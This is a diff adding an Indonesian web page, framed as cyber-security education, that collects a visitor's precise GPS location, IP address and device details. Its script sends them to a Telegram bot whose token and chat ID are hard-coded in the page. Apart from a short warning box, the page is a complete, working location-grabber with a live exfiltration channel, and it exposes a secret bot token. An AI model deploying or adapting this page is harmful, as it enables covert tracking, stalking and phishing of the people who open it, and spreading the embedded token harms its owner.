@@ -1,0 +1,515 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Edukasi Keamanan Siber - Pelacakan Lokasi</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #1a2a6c, #b21f1f, #fdbb2d);
+            color: #fff;
+            line-height: 1.6;
+            min-height: 100vh;
+            padding: 20px;
+        }
+        
+        .container {
+            max-width: 800px;
+            margin: 0 auto;
+            background-color: rgba(0, 0, 0, 0.7);
+            border-radius: 15px;
+            padding: 30px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.5);
+        }
+        
+        header {
+            text-align: center;
+            margin-bottom: 30px;
+            padding-bottom: 20px;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.2);
+        }
+        
+        h1 {
+            font-size: 2.5rem;
+            margin-bottom: 10px;
+            text-shadow: 2px 2px 4px rgba(0, 0, 0, 0.5);
+        }
+        
+        .warning {
+            background-color: rgba(255, 0, 0, 0.2);
+            border-left: 5px solid #ff3333;
+            padding: 15px;
+            margin: 20px 0;
+            border-radius: 5px;
+        }
+        
+        .info-box {
+            background-color: rgba(0, 100, 255, 0.2);
+            border-left: 5px solid #3399ff;
+            padding: 15px;
+            margin: 20px 0;
+            border-radius: 5px;
+        }
+        
+        .config-section {
+            background-color: rgba(0, 100, 255, 0.2);
+            padding: 20px;
+            border-radius: 10px;
+            margin: 20px 0;
+        }
+        
+        .demo-section {
+            background-color: rgba(255, 255, 255, 0.1);
+            padding: 20px;
+            border-radius: 10px;
+            margin: 20px 0;
+        }
+        
+        .location-data {
+            margin-top: 20px;
+            padding: 15px;
+            background-color: rgba(0, 0, 0, 0.3);
+            border-radius: 8px;
+            display: none;
+        }
+        
+        .btn {
+            display: inline-block;
+            background: linear-gradient(to right, #4CAF50, #45a049);
+            color: white;
+            padding: 12px 24px;
+            border: none;
+            border-radius: 5px;
+            cursor: pointer;
+            font-size: 16px;
+            font-weight: bold;
+            margin: 10px 5px;
+            transition: all 0.3s ease;
+            text-decoration: none;
+        }
+        
+        .btn:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.3);
+        }
+        
+        .btn-danger {
+            background: linear-gradient(to right, #f44336, #d32f2f);
+        }
+        
+        .btn-secondary {
+            background: linear-gradient(to right, #757575, #616161);
+        }
+        
+        .btn-telegram {
+            background: linear-gradient(to right, #0088cc, #006699);
+        }
+        
+        footer {
+            text-align: center;
+            margin-top: 30px;
+            padding-top: 20px;
+            border-top: 1px solid rgba(255, 255, 255, 0.2);
+            font-size: 0.9rem;
+            opacity: 0.8;
+        }
+        
+        .coordinates {
+            font-family: monospace;
+            background-color: rgba(0, 0, 0, 0.5);
+            padding: 10px;
+            border-radius: 5px;
+            margin: 10px 0;
+        }
+        
+        .map-link {
+            color: #4CAF50;
+            text-decoration: none;
+            font-weight: bold;
+        }
+        
+        .map-link:hover {
+            text-decoration: underline;
+        }
+        
+        .status {
+            padding: 10px;
+            border-radius: 5px;
+            margin: 10px 0;
+            display: none;
+        }
+        
+        .status.success {
+            background-color: rgba(76, 175, 80, 0.2);
+            border-left: 5px solid #4CAF50;
+        }
+        
+        .status.error {
+            background-color: rgba(244, 67, 54, 0.2);
+            border-left: 5px solid #f44336;
+        }
+        
+        .status.info {
+            background-color: rgba(33, 150, 243, 0.2);
+            border-left: 5px solid #2196F3;
+        }
+        
+        .bot-info {
+            background-color: rgba(0, 136, 204, 0.2);
+            padding: 15px;
+            border-radius: 8px;
+            margin: 15px 0;
+        }
+        
+        @media (max-width: 600px) {
+            .container {
+                padding: 15px;
+            }
+            
+            h1 {
+                font-size: 2rem;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <header>
+            <h1>Edukasi Keamanan Siber</h1>
+            <p class="subtitle">Integrasi Pelacakan Lokasi dengan Telegram</p>
+        </header>
+        
+        <div class="warning">
+            <strong>PERINGATAN KEAMANAN:</strong> 
+            <ul>
+                <li>Halaman ini dibuat semata-mata untuk tujuan edukasi keamanan siber</li>
+                <li>Token bot disimpan di frontend - ini TIDAK AMAN untuk produksi</li>
+                <li>Penggunaan teknik ini untuk phishing adalah ilegal dan tidak etis</li>
+            </ul>
+        </div>
+        
+        <div class="config-section">
+            <h2>Bot Telegram Terkonfigurasi</h2>
+            
+            <div class="bot-info">
+                <h3>📱 Bot Telegram Aktif</h3>
+                <p><strong>Chat ID:</strong> 8299487487</p>
+                <p><strong>Status:</strong> <span id="botStatusText">Mengecek...</span></p>
+                <p><strong>Pesan Terakhir:</strong> <span id="lastMessage">-</span></p>
+            </div>
+            
+            <button id="testBot" class="btn btn-telegram">Test Koneksi Bot</button>
+            <div id="botStatus" class="status"></div>
+        </div>
+        
+        <div class="demo-section">
+            <h2>Demonstrasi: Pelacakan Lokasi + Telegram</h2>
+            <p>Contoh di bawah ini menunjukkan bagaimana website bisa meminta akses ke lokasi Anda dan mengirimkannya ke bot Telegram:</p>
+            
+            <button id="getLocation" class="btn">🚀 Dapatkan Lokasi & Kirim ke Telegram</button>
+            <button id="getLocationNoSend" class="btn btn-secondary">📍 Lihat Lokasi Saja (Tidak Kirim)</button>
+            <button id="resetDemo" class="btn btn-secondary">🔄 Reset Demo</button>
+            
+            <div id="locationData" class="location-data">
+                <h3>📊 Data Lokasi yang Dapat Diakses:</h3>
+                <div class="coordinates">
+                    <p><strong>Latitude:</strong> <span id="latitude">-</span></p>
+                    <p><strong>Longitude:</strong> <span id="longitude">-</span></p>
+                    <p><strong>Akurasi:</strong> <span id="accuracy">-</span> meter</p>
+                    <p><strong>Perkiraan Alamat:</strong> <span id="address">-</span></p>
+                    <p><strong>User Agent:</strong> <span id="userAgent">-</span></p>
+                    <p><strong>Waktu Akses:</strong> <span id="accessTime">-</span></p>
+                    <p><strong>IP Address:</strong> <span id="ipAddress">Mendeteksi...</span></p>
+                </div>
+                <p>🗺️ Lihat di peta: 
+                    <a id="mapLink" class="map-link" href="#" target="_blank">Buka Google Maps</a>
+                </p>
+                
+                <div id="telegramStatus" class="status"></div>
+            </div>
+        </div>
+        
+        <div class="info-box">
+            <h3>📖 Cara Kerja Sistem:</h3>
+            <ol>
+                <li>User mengklik tombol dan memberikan izin akses lokasi</li>
+                <li>Browser mengambil data GPS perangkat</li>
+                <li>Data dikirim via API Telegram ke bot</li>
+                <li>Bot mengirimkan notifikasi ke pemilik dengan informasi lengkap</li>
+                <li>Data juga ditampilkan di halaman untuk transparansi</li>
+            </ol>
+        </div>
+        
+        <footer>
+            <p>Halaman Edukasi Keamanan Siber &copy; 2023 - Untuk tujuan pembelajaran saja</p>
+            <p>🔒 Ingat: Selalu berhati-hati dengan website yang meminta informasi pribadi atau akses lokasi.</p>
+        </footer>
+    </div>
+
+    <script>
+        // ==================== KONFIGURASI BOT TELEGRAM ====================
+        // PERINGATAN: Menyimpan token di frontend TIDAK AMAN untuk produksi!
+        const BOT_TOKEN = "8469316127:AAFll2rFUpbjskuhXcUAdkDkV_jRWAJNWgg";
+        const CHAT_ID = "8299487487";
+        // ==================================================================
+
+        // Elemen DOM
+        const testBotBtn = document.getElementById('testBot');
+        const botStatus = document.getElementById('botStatus');
+        const botStatusText = document.getElementById('botStatusText');
+        const lastMessage = document.getElementById('lastMessage');
+        const getLocationBtn = document.getElementById('getLocation');
+        const getLocationNoSendBtn = document.getElementById('getLocationNoSend');
+        const resetDemoBtn = document.getElementById('resetDemo');
+        const locationData = document.getElementById('locationData');
+        const telegramStatus = document.getElementById('telegramStatus');
+        
+        // Variabel untuk menyimpan data
+        let userLocation = null;
+        let userIP = '';
+        
+        // Event Listeners
+        document.addEventListener('DOMContentLoaded', initializeApp);
+        testBotBtn.addEventListener('click', testBotConnection);
+        getLocationBtn.addEventListener('click', () => getUserLocation(true));
+        getLocationNoSendBtn.addEventListener('click', () => getUserLocation(false));
+        resetDemoBtn.addEventListener('click', resetDemo);
+        
+        // Inisialisasi aplikasi
+        async function initializeApp() {
+            // Test koneksi bot otomatis saat load
+            await testBotConnection();
+            
+            // Dapatkan IP address pengguna
+            getUserIP();
+            
+            // Tampilkan user agent
+            document.getElementById('userAgent').textContent = navigator.userAgent;
+        }
+        
+        // Fungsi untuk mendapatkan IP pengguna
+        async function getUserIP() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                userIP = data.ip;
+                document.getElementById('ipAddress').textContent = userIP;
+            } catch (error) {
+                document.getElementById('ipAddress').textContent = 'Tidak dapat mendeteksi';
+            }
+        }
+        
+        // Fungsi untuk menguji koneksi bot Telegram
+        async function testBotConnection() {
+            showStatus(botStatus, 'info', '🔄 Mengecek koneksi ke bot Telegram...');
+            
+            try {
+                // Cek informasi bot
+                const botInfo = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getMe`);
+                const botData = await botInfo.json();
+                
+                if (botData.ok) {
+                    botStatusText.textContent = `✅ Terhubung - ${botData.result.first_name} (@${botData.result.username})`;
+                    showStatus(botStatus, 'success', `✅ Bot terhubung: ${botData.result.first_name} (@${botData.result.username})`);
+                    
+                    // Dapatkan pesan terakhir
+                    await getLastMessage();
+                } else {
+                    botStatusText.textContent = '❌ Gagal terhubung';
+                    showStatus(botStatus, 'error', `❌ Gagal terhubung: ${botData.description}`);
+                }
+            } catch (error) {
+                botStatusText.textContent = '❌ Error koneksi';
+                showStatus(botStatus, 'error', `❌ Error: ${error.message}`);
+            }
+        }
+        
+        // Fungsi untuk mendapatkan pesan terakhir
+        async function getLastMessage() {
+            try {
+                const updates = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getUpdates`);
+                const updatesData = await updates.json();
+                
+                if (updatesData.ok && updatesData.result.length > 0) {
+                    const lastUpdate = updatesData.result[updatesData.result.length - 1];
+                    if (lastUpdate.message && lastUpdate.message.text) {
+                        lastMessage.textContent = lastUpdate.message.text.substring(0, 50) + '...';
+                    }
+                }
+            } catch (error) {
+                console.error('Error getting last message:', error);
+            }
+        }
+        
+        // Fungsi untuk mendapatkan lokasi pengguna
+        function getUserLocation(sendToTelegram) {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    async (position) => {
+                        userLocation = position;
+                        await showPosition(position);
+                        if (sendToTelegram) {
+                            await sendToTelegramBot(position);
+                        }
+                    }, 
+                    showError, 
+                    {
+                        enableHighAccuracy: true,
+                        timeout: 15000,
+                        maximumAge: 0
+                    }
+                );
+            } else {
+                alert("❌ Geolocation tidak didukung oleh browser ini.");
+            }
+        }
+        
+        // Fungsi untuk menampilkan data lokasi
+        async function showPosition(position) {
+            const latitude = position.coords.latitude;
+            const longitude = position.coords.longitude;
+            const accuracy = position.coords.accuracy;
+            
+            document.getElementById('latitude').textContent = latitude;
+            document.getElementById('longitude').textContent = longitude;
+            document.getElementById('accuracy').textContent = accuracy;
+            document.getElementById('accessTime').textContent = new Date().toLocaleString('id-ID');
+            
+            // Membuat link Google Maps
+            const mapUrl = `https://www.google.com/maps?q=${latitude},${longitude}&z=16`;
+            document.getElementById('mapLink').href = mapUrl;
+            
+            // Mendapatkan perkiraan alamat
+            await getApproximateAddress(latitude, longitude);
+            
+            locationData.style.display = 'block';
+        }
+        
+        // Fungsi untuk mengirim data ke Telegram
+        async function sendToTelegramBot(position) {
+            const latitude = position.coords.latitude;
+            const longitude = position.coords.longitude;
+            const accuracy = position.coords.accuracy;
+            const userAgent = navigator.userAgent;
+            const timestamp = new Date().toLocaleString('id-ID');
+            
+            // Format pesan untuk Telegram
+            const message = `
+🚨 *DATA LOKASI DITERIMA* 🚨
+
+📍 *Koordinat GPS:*
+- Latitude: \`${latitude}\`
+- Longitude: \`${longitude}\`
+- Akurasi: ${accuracy} meter
+
+🗺️ [Buka di Google Maps](https://www.google.com/maps?q=${latitude},${longitude})
+
+🌐 *Informasi Perangkat:*
+- IP: ${userIP}
+- Browser: ${navigator.userAgent}
+- Bahasa: ${navigator.language}
+- Platform: ${navigator.platform}
+
+🕐 *Waktu Akses:* ${timestamp}
+
+👤 *Data Tambahan:*
+- Layar: ${screen.width}x${screen.height}
+- Cookies: ${navigator.cookieEnabled ? 'Aktif' : 'Non-aktif'}
+- Online: ${navigator.onLine ? 'Ya' : 'Tidak'}
+
+⚠️ *CATATAN EDUKASI:*
+Data ini dikumpulkan untuk demonstrasi keamanan siber. 
+Selalu periksa keamanan website sebelum memberikan akses lokasi.
+            `;
+            
+            try {
+                showStatus(telegramStatus, 'info', '📤 Mengirim data ke Telegram...');
+                
+                const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'Markdown',
+                        disable_web_page_preview: false
+                    })
+                });
+                
+                const data = await response.json();
+                
+                if (data.ok) {
+                    showStatus(telegramStatus, 'success', '✅ Data berhasil dikirim ke Telegram!');
+                    // Update pesan terakhir
+                    lastMessage.textContent = 'Lokasi terdeteksi - ' + new Date().toLocaleTimeString();
+                } else {
+                    showStatus(telegramStatus, 'error', `❌ Gagal mengirim: ${data.description}`);
+                }
+            } catch (error) {
+                showStatus(telegramStatus, 'error', `❌ Error: ${error.message}`);
+            }
+        }
+        
+        // Fungsi untuk mendapatkan perkiraan alamat
+        async function getApproximateAddress(lat, lng) {
+            try {
+                const response = await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${lat}&lon=${lng}&zoom=18&addressdetails=1`);
+                const data = await response.json();
+                
+                if (data.display_name) {
+                    document.getElementById('address').textContent = data.display_name;
+                } else {
+                    document.getElementById('address').textContent = "Tidak dapat menentukan alamat";
+                }
+            } catch (error) {
+                document.getElementById('address').textContent = "Error mendapatkan alamat";
+            }
+        }
+        
+        // Fungsi untuk menampilkan error
+        function showError(error) {
+            let message = "❌ Terjadi kesalahan saat mengambil lokasi: ";
+            
+            switch(error.code) {
+                case error.PERMISSION_DENIED:
+                    message += "Anda menolak permintaan akses lokasi.";
+                    break;
+                case error.POSITION_UNAVAILABLE:
+                    message += "Informasi lokasi tidak tersedia.";
+                    break;
+                case error.TIMEOUT:
+                    message += "Permintaan lokasi timeout.";
+                    break;
+                case error.UNKNOWN_ERROR:
+                    message += "Kesalahan tidak diketahui terjadi.";
+                    break;
+            }
+            
+            showStatus(telegramStatus, 'error', message);
+        }
+        
+        // Fungsi untuk reset demo
+        function resetDemo() {
+            locationData.style.display = 'none';
+            telegramStatus.style.display = 'none';
+            userLocation = null;
+        }
+        
+        // Fungsi untuk menampilkan status
+        function showStatus(element, type, message) {
+            element.textContent = message;
+            element.className = 'status ' + type;
+            element.style.display = 'block';
+        }
+    </script>
+</body>
+</html>
